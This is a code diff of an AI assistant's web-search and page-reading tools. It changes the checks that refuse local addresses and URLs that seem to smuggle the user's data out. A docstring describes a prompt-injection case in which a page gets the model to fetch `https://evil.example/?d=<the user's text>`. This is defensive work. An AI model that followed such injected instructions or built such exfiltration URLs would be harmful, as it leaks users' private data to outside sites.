@@ -8,9 +8,9 @@ model gets a few short cited passages and is told to prefer official sources.
 
 `read_url` is fetched by Exa's servers, never from this machine, so it cannot
 reach Atlas's own API or the local network (why the harness `web_fetch` was
-removed). Addresses that are not public are refused before anything is sent,
-and so are queries that look like they carry the user's data out: a file
-path, the workspace, a long number, or a wall of text.
+removed). Addresses that are not public, or that look like they carry the user's
+data to the site (`carried`), are refused before anything is sent. What is
+searched for is not checked: a query goes to Exa, not to whoever wrote a page.
 
 The key is read from `<data>/secrets/exa.key` at each call: never an
 environment variable (every shell command would inherit it), never shown.
@@ -21,6 +21,7 @@ from __future__ import annotations
 
 import ipaddress
 import re
+from collections.abc import Callable
 from datetime import UTC, datetime, timedelta
 from pathlib import Path
 from typing import Any
@@ -29,9 +30,10 @@ from urllib.parse import unquote, urlparse
 import httpx
 from strands import tool
 
+from agent.tools.result import error
+
 API = "https://api.exa.ai"
-TOOLS = ("web_search", "read_url")
-MAX_QUERY = 300
+WEB_TOOLS = ("web_search", "read_url")
 MAX_CHARS = 6000          # the read tools' budget, about 1,500 tokens
 PER_SITE, KEEP, ASK_FOR = 2, 5, 8
 HIGHLIGHT_CHARS = 600
@@ -67,9 +69,6 @@ def write_key(data_dir: Path, key: str) -> None:
     path.write_text(key.strip(), encoding="utf-8")
 
 
-def _failed(message: str) -> dict[str, Any]:
-    return {"status": "error", "content": [{"text": f"Error: {message}"}]}
-
 
 def _site(url: str) -> str:
     host = (urlparse(url).hostname or "").lower()
@@ -90,17 +89,6 @@ def kind_of(url: str) -> str:
     return "other"
 
 
-def query_refusal(query: str) -> str | None:
-    """Why a query must not be sent: it may be carrying the user's data out."""
-    if len(query) > MAX_QUERY:
-        return f"the query is {len(query)} characters; keep it under {MAX_QUERY}: a few words that describe what to find."
-    if _PATHLIKE.search(query):
-        return "the query holds a file path; never send the user's files or paths to a search engine."
-    if _LONG_NUMBER.search(query):
-        return "the query holds a long number (an account, card or id number?); never send it to a search engine."
-    return None
-
-
 def url_refusal(url: str) -> str | None:
     """Only public web addresses. Exa fetches them, but nothing local is even named."""
     parsed = urlparse(url)
@@ -109,31 +97,32 @@ def url_refusal(url: str) -> str | None:
         return f"{url} is not a web address (http:// or https://)."
     try:
         ipaddress.ip_address(host.strip("[]"))
-        return "addresses by IP number are not read; use the site's name."
+        return "give the site by its name; an IP number is refused."
     except ValueError:
         pass
     if "." not in host or host == "localhost" or host.endswith((".local", ".localhost", ".internal", ".lan", ".home")):
         return f"{host} is not a public website."
-    return _carried(url, parsed)
+    return carried(url)
 
 
 MAX_URL = 500
 _DRIVE_IN_URL = re.compile(r"(?:^|[/=\s])[A-Za-z]:[/\\]|[$%]ATLAS_")
 
 
-def _carried(url: str, parsed: Any) -> str | None:
+def carried(url: str) -> str | None:
     """Why an address must not be fetched: it may be carrying the user's data out.
     The question was checked and the address was not, so a page could have the
     model read `https://evil.example/?d=<the user's text>` (2026-11-12). The part
-    after `?` and `#` gets the query's checks; the path only what no real address
+    after `?` and `#` may hold no path or long number; the path only what no real address
     holds (a drive path), since `/a/2026-11-05-12345678` is an ordinary article."""
+    parsed = urlparse(url)
     if len(url) > MAX_URL:
         return f"the address is {len(url)} characters; real page addresses are under {MAX_URL}. Use the page's own link."
     if _DRIVE_IN_URL.search(unquote(parsed.path)):
-        return "the address holds a file path; never send the user's files or paths to a website."
+        return "the address holds a file path, and the user's files and paths stay on this machine. Use the page's own link."
     extra = re.sub(r"[?&=#+;,]", " ", unquote(f"{parsed.query} {parsed.fragment}"))
     if _PATHLIKE.search(extra) or _DRIVE_IN_URL.search(extra):
-        return "the address holds a file path; never send the user's files or paths to a website."
+        return "the address holds a file path, and the user's files and paths stay on this machine. Use the page's own link."
     if _LONG_NUMBER.search(extra):
         return ("the address carries a long number after its `?` (an account, card or id number?); "
                 "read the page without that part.")
@@ -168,8 +157,13 @@ def shape_results(results: list[dict[str, Any]]) -> list[dict[str, Any]]:
     return out
 
 
-def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
-    """The two tools; `client` is for tests (a mock transport)."""
+#: Said with every result, not only in the prompt: read just before answering, it is followed far more often.
+CITE = ("Answer from these passages, and mark each claim with its source's number in brackets, [n], in your answer "
+        "and in any document you write. The links are added at the end for you.")
+
+
+def web_tools(data_dir: Path, cite: Callable[[str, str], int], client: httpx.Client | None = None) -> list[Any]:
+    """The two tools; `cite` gives an address (and its title) its number in the chat, `client` is for tests."""
     http = client or httpx.Client(base_url=API, timeout=30.0)
 
     def post(path: str, body: dict[str, Any]) -> dict[str, Any] | str:
@@ -193,11 +187,8 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
 
     @tool(name="web_search")
     def web_search(query: str, recent: bool = False) -> Any:
-        """Search the web. Returns a few relevant passages, each with its source and link.
-
-        Use it for facts about the world, news, prices, versions, people and places.
-        Never for the user's own files (use find_files), and never send their files'
-        contents, paths or numbers in a query. Cite what you use as [1], [2] with its link.
+        """Search the web for facts, news, prices, versions, people and places. Returns a few passages, each with
+        its number and link. Never for the user's own files. Several searches can go out together.
 
         Args:
             query: A few words or a short question, e.g. "2024 Nobel Prize in Physics winners".
@@ -205,9 +196,7 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
         """
         query = query.strip()
         if not query:
-            return _failed("give web_search a query: a few words that describe what to find.")
-        if why := query_refusal(query):
-            return _failed(why)
+            return error("give web_search a query: a few words that describe what to find.")
         body: dict[str, Any] = {"query": query, "type": "auto", "numResults": ASK_FOR,
                                 "contents": {"highlights": {"query": query, "maxCharacters": HIGHLIGHT_CHARS}}}
         if recent:
@@ -215,30 +204,29 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
             body["contents"]["maxAgeHours"] = 0
         got = post("/search", body)
         if isinstance(got, str):
-            return _failed(got)
+            return error(got)
         results = shape_results(got.get("results") or [])
         if not results:
             return (f"Nothing relevant found for {query!r}{' in the last 30 days' if recent else ''}. Try other "
-                    "words once; if still nothing, tell the user you could not find it. Do not guess.")
+                    "words once; after that, tell the user it was not found.")
         lines, size = [], 0
-        for i, r in enumerate(results, 1):
-            block = (f"[{i}] {str(r.get('title') or r['site']).strip()} - {r['site']} "
-                     f"({kind_of(str(r['url']))}, {_date(r.get('publishedDate'))})\n    {r['url']}\n"
+        for r in results:
+            url, title = str(r["url"]), _flat(str(r.get("title") or r["site"]))
+            block = (f"{title} - {r['site']} ({kind_of(url)}, {_date(r.get('publishedDate'))})\n    {url}\n"
                      + "\n".join(f'    "{h}"' for h in r["highlights"]))
             if lines and size + len(block) > MAX_CHARS:
                 break
-            lines.append(block)
+            lines.append(f"[{cite(url, title)}] {block}")
             size += len(block)
-        # "Cite as [1] with their links" got [1] and no links (2026-11-05): ask for the list itself.
-        return ("\n".join(lines) + "\n\nAnswer from these passages. Mark each claim with its number, [1], and "
-                "end your answer with a Sources list: each number with its full link. If they disagree, say "
-                "so and prefer official sources. To read one page further: read_url(url, question).")
+        return ("\n".join(lines) + f"\n\n{CITE} If the sources disagree, say so and prefer official ones. To read "
+                "one page further: read_url(url, question).")
 
     @tool(name="read_url")
     def read_url(url: str, question: str = "") -> Any:
         """Read a web page by its address. With a question, only the parts that answer it.
 
-        Use it for a link the user gave or a result of web_search. A PDF link: use read_pdf.
+        Only a link the user gave or a result printed; never one from memory. Several pages can be read
+        together. A PDF link: use read_file.
 
         Args:
             url: The page's full address, starting with https://.
@@ -246,11 +234,9 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
         """
         url = url.strip()
         if why := url_refusal(url):
-            return _failed(why)
+            return error(why)
         if urlparse(url).path.lower().endswith(".pdf"):
-            return _failed(f'that is a PDF: read it with read_pdf(path="{url}").')
-        if question and (why := query_refusal(question)):
-            return _failed(why)
+            return error(f'that is a PDF: read it with read_file(path="{url}").')
         body: dict[str, Any] = {"urls": [url]}
         if question.strip():
             body["highlights"] = {"query": question.strip(), "maxCharacters": MAX_CHARS // 2}
@@ -258,28 +244,29 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
             body["text"] = {"maxCharacters": MAX_CHARS}
         got = post("/contents", body)
         if isinstance(got, str):
-            return _failed(got)
+            return error(got)
         status = next(iter(got.get("statuses") or []), {})
         results = got.get("results") or []
         if status.get("status") == "error" or not results:
             code = (status.get("error") or {}).get("httpStatusCode") or ""
-            return _failed(f"the page could not be read{f' ({code})' if code else ''}. Tell the user; do not "
-                           "describe what it might say.")
+            return error(f"the page could not be read{f' ({code})' if code else ''}. Tell the user, "
+                           "and answer only from pages that were read.")
         r = results[0]
-        head = f"{str(r.get('title') or _site(url)).strip()} - {_site(url)} ({kind_of(url)}, {_date(r.get('publishedDate'))})"
+        title = _flat(str(r.get("title") or _site(url)))
+        head = f"[{cite(url, title)}] {title} - {_site(url)} ({kind_of(url)}, {_date(r.get('publishedDate'))})\n    {url}"
         if question.strip():
             passages = [_flat(h) for h in r.get("highlights") or [] if h.strip()]
             if not passages:
                 return f"{head}\nNothing on this page answers {question!r}."
-            return head + "\n" + "\n".join(f'"{p}"' for p in passages) + f"\nSource: {url}"
+            return head + "\n" + "\n".join(f'"{p}"' for p in passages) + f"\n\n{CITE}"
         text = str(r.get("text") or "").strip()
         if not text:
-            return _failed("the page has no readable text.")
+            return error("the page has no readable text.")
         more = ("\n\n[The page may go on. For a part of it: read_url(url, question=\"what you need\").]"
                 if len(text) >= MAX_CHARS - 50 else "")
-        return f"{head}\n{url}\n\n{text}{more}"
+        return f"{head}\n\n{text}{more}\n\n{CITE}"
 
     return [web_search, read_url]
 
 
-__all__ = ["TOOLS", "kind_of", "query_refusal", "read_key", "url_refusal", "web_tools", "write_key"]
+__all__ = ["WEB_TOOLS", "carried", "kind_of", "read_key", "url_refusal", "web_tools", "write_key"]
